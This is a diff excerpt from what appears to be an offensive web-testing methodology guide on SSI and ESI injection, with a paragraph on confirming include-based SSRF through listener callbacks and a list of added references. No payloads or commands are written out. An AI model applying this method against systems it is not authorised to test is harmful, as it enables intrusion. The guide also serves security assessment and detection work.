+A consumed include tag with no visible output is ambiguous evidence, and resolving the ambiguity is part of the methodology. Three states produce the same empty hole in the page: the processor fetched the URL and the fetch returned an empty or error body that `onerror="continue"` swallowed; the processor fetched and the listener was unreachable from the surrogate's egress (a network-path fact, not a parsing fact); or a different layer stripped the tag without processing it. Disambiguate before claiming the include rung: pair every include probe with the listener callback (a callback with an empty in-page result still proves the fetch), vary the target between the listener and a known-good origin fragment (the fragment's content appearing proves fetch-and-splice end to end), and treat "tag gone, no callback, no fragment content" as **processing suspected, include unproven** — report it at the processing rung, not the SSRF rung.
+
 ## Evidence & reporting
 
 Report each confirmed issue in Evidence -> Finding -> Path format.
@@ -754,6 +1054,12 @@ Detection engineering notes (for the blue-team half of the report):
 - Engine documentation — Jinja2 Sandbox documentation; Twig Sandbox documentation; Apache FreeMarker FAQ on uploaded templates and the Configurable API; Apache Velocity developer documentation; Thymeleaf documentation on expression preprocessing and restricted expressions; Handlebars runtime options (`allowProtoPropertiesByDefault`, `allowProtoMethodsByDefault`).
 - MITRE ATT&CK — T1190 Exploit Public-Facing Application; T1059 Command and Scripting Interpreter; T1083 File and Directory Discovery; T1005 Data from Local System.
 - HackTricks and PayloadsAllTheThings SSTI pages — used as practitioner indexes for engine coverage cross-checking only; every technique retained here was verified against the primary sources above.
+- OWASP Web Security Testing Guide — WSTG-INPV-08, Testing for SSI Injection (CWE-97; the directive character set and the `echo` / `exec` / `include` probe family).
+- Apache HTTP Server documentation — `mod_include` (directive set, `Options Includes` / `IncludesNOEXEC`, `XBitHack`, the default processing-error message); nginx documentation — `ngx_http_ssi_module` (command set, `ssi on;`, and the absence of an `exec` command); Microsoft IIS documentation — Server-Side Includes directives and the `SSIExecDisable` setting.
+- W3C — ESI Language Specification 1.0 (NOTE, 2001; tag set, `$(VAR)` / `$(VAR{key})` variable syntax, `Surrogate-Control` opt-in model).
+- GoSecure — Louis Dion-Marcil, Laurent Desaulniers, Olivier Bilodeau, "Beyond XSS: Edge Side Include Injection" (Black Hat USA 2018 whitepaper; the per-processor capability survey behind the include/vars/cookie-access distinctions, the SSRF and `HttpOnly`-bypass shapes, and the XSLT-adjacent findings). ESI injection also appeared in PortSwigger's Top 10 Web Hacking Techniques of 2018.
+- Vendor documentation — Akamai Edge Side Includes (full tag and variable support); Varnish ESI documentation (`beresp.do_esi`, supported tag subset, no variable substitution in Varnish Cache); Fastly ESI documentation (supported subset, `Surrogate-Control` opt-in).
+- CWE-97 (Improper Neutralization of Server-Side Includes (SSI) Within a Web Page); CWE-918 (Server-Side Request Forgery) for the surrogate-fetch shape in ESI exploitation.
 
 ---
 *Part of Muse-Red by adip (adiprmx) — the original library at github.com/adiprmx/Muse-Red. © 2026 adip, licensed under the Muse-Red License (MRL) v1.0.*
